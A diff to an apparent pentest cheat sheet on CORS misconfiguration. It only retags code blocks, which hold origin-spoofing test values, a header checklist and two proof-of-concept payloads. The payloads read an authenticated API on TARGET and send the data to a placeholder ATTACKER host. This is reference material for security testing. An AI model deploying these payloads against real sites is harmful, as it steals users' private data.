@@ -40,25 +40,25 @@ Cross-Origin Resource Sharing controls which external origins may read responses
 <summary>Origin Reflection Tests</summary>
 
 {% code title="Reflected origin test" overflow="wrap" %}
-```text
+```http
 Origin: https://evil.com → check if Access-Control-Allow-Origin echoes it
 ```
 {% endcode %}
 
 {% code title="Null origin test" overflow="wrap" %}
-```text
+```http
 Origin: null → check if null origin is allowed
 ```
 {% endcode %}
 
 {% code title="Subdomain suffix confusion" overflow="wrap" %}
-```text
+```http
 Origin: https://trusted.com.evil.com → subdomain suffix match
 ```
 {% endcode %}
 
 {% code title="Domain prefix confusion" overflow="wrap" %}
-```text
+```http
 Origin: https://eviltrusted.com → prefix match
 ```
 {% endcode %}
@@ -76,13 +76,13 @@ Check if Access-Control-Allow-Credentials: true with reflected origin
 <summary>Exploitation PoCs</summary>
 
 {% code title="Steal data via reflected origin" overflow="wrap" %}
-```text
+```html
 <script>fetch("https://TARGET/api/sensitive",{credentials:"include"}).then(r=>r.text()).then(d=>fetch("https://ATTACKER/log?d="+btoa(d)))</script>
 ```
 {% endcode %}
 
 {% code title="Null origin exploit via sandboxed iframe" overflow="wrap" %}
-```text
+```html
 <iframe sandbox="allow-scripts" srcdoc="<script>fetch('https://TARGET/api/sensitive',{credentials:'include'}).then(r=>r.text()).then(d=>fetch('https://ATTACKER/log?d='+btoa(d)))</script>"></iframe>
 ```
 {% endcode %}
@@ -100,25 +100,25 @@ Host PoC on subdomain of trusted domain if wildcard CORS configured
 <summary>Detection Headers</summary>
 
 {% code title="Wildcard — no credential theft possible" overflow="wrap" %}
-```text
+```http
 Access-Control-Allow-Origin: *
 ```
 {% endcode %}
 
 {% code title="Invalid but some servers misconfigure" overflow="wrap" %}
-```text
+```http
 Access-Control-Allow-Origin: * + Allow-Credentials: true
 ```
 {% endcode %}
 
 {% code title="CRITICAL — full credential theft" overflow="wrap" %}
-```text
+```http
 Access-Control-Allow-Origin: <reflected> + Allow-Credentials: true
 ```
 {% endcode %}
 
 {% code title="Null origin with credentials — exploitable" overflow="wrap" %}
-```text
+```http
 Access-Control-Allow-Origin: null + Allow-Credentials: true
 ```
 {% endcode %}
